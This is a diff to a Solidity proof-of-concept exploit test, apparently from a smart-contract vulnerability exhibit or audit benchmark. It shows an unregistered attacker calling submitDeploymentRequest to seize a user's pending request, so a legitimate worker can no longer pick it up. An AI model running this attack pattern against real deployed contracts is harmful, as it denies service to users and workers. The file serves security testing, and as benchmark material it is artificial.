@@ -3,67 +3,45 @@ pragma solidity ^0.8.26;
 
 import "./ExhibitHarness.sol";
 
-contract SimpleNFT_149_L05_r1 {
-    mapping(uint256 => address) public ownerOf;
-
-    function mint(address to, uint256 id) external {
-        ownerOf[id] = to;
-    }
-}
-
 contract Exploit_149_L05_r1 is ExhibitHarness {
-    address private attacker;
-    address private user;
-    SimpleNFT_149_L05_r1 private nft;
-    bytes32 private pid1;
-    bytes32 private pid2;
-    bytes32 private req1;
-    bytes32 private req2;
-
-    function _setupRequests() private {
-        attacker = address(0xA77AC);
-        user = address(0xBEEF);
-
-        _attacker(attacker);
+    function exploit() internal override {
         _impact("token_decimals", 18);
         _impact("cond_front_run", 1);
 
-        nft = new SimpleNFT_149_L05_r1();
-        blueprint.setNFTContractAddress(address(nft));
-        nft.mint(user, 1);
-        nft.mint(user, 2);
+        address user = address(0xCAFE);
+        address attacker = address(0xB0B);
+        _attacker(attacker);
 
-        pid1 = keccak256("project-1");
-        pid2 = keccak256("project-2");
-
-        vm.prank(user);
-        req1 = blueprint.createAgentWithNFT(pid1, "proposal-1", address(0), "server-1", 1);
-
-        vm.prank(user);
-        req2 = blueprint.createAgentWithNFT(pid2, "proposal-2", address(0), "server-2", 2);
-
+        // Legitimate worker registers a public key.
         vm.prank(workerAddress);
         blueprint.setWorkerPublicKey(hex"1234");
-    }
 
-    function exploit() internal override {
-        _setupRequests();
+        bytes32 pid1 = bytes32(uint256(1));
+        bytes32 pid2 = bytes32(uint256(2));
 
+        vm.prank(user);
+        bytes32 req1 = blueprint.createProjectIDAndDeploymentRequest(pid1, "proposal1", "server");
+        vm.prank(user);
+        bytes32 req2 = blueprint.createProjectIDAndDeploymentRequest(pid2, "proposal2", "server");
+
+        // Before attack: legitimate worker can pick up a fresh request.
         bytes memory data1 = abi.encodeWithSignature(
             "submitDeploymentRequest(bytes32,bytes32)", pid1, req1
         );
         vm.prank(workerAddress);
-        bool okBefore = _probe("workerSubmit", address(blueprint), data1);
-        assertTrue(okBefore, "legit worker should submit before attack");
+        bool okBefore = _probe("workerPickup", address(blueprint), data1);
+        assertTrue(okBefore, "legitimate worker pickup before attack failed");
 
+        // Attacker is unregistered, has zero token balance and no approvals.
         vm.prank(attacker);
         blueprint.submitDeploymentRequest(pid2, req2);
 
+        // After attack: legitimate worker cannot pick up the fresh request.
         bytes memory data2 = abi.encodeWithSignature(
             "submitDeploymentRequest(bytes32,bytes32)", pid2, req2
         );
         vm.prank(workerAddress);
-        bool okAfter = _probe("workerSubmit", address(blueprint), data2);
-        assertFalse(okAfter, "legit worker blocked after attacker pickup");
+        bool okAfter = _probe("workerPickup", address(blueprint), data2);
+        assertFalse(okAfter, "legitimate worker pickup after attack should revert");
     }
 }
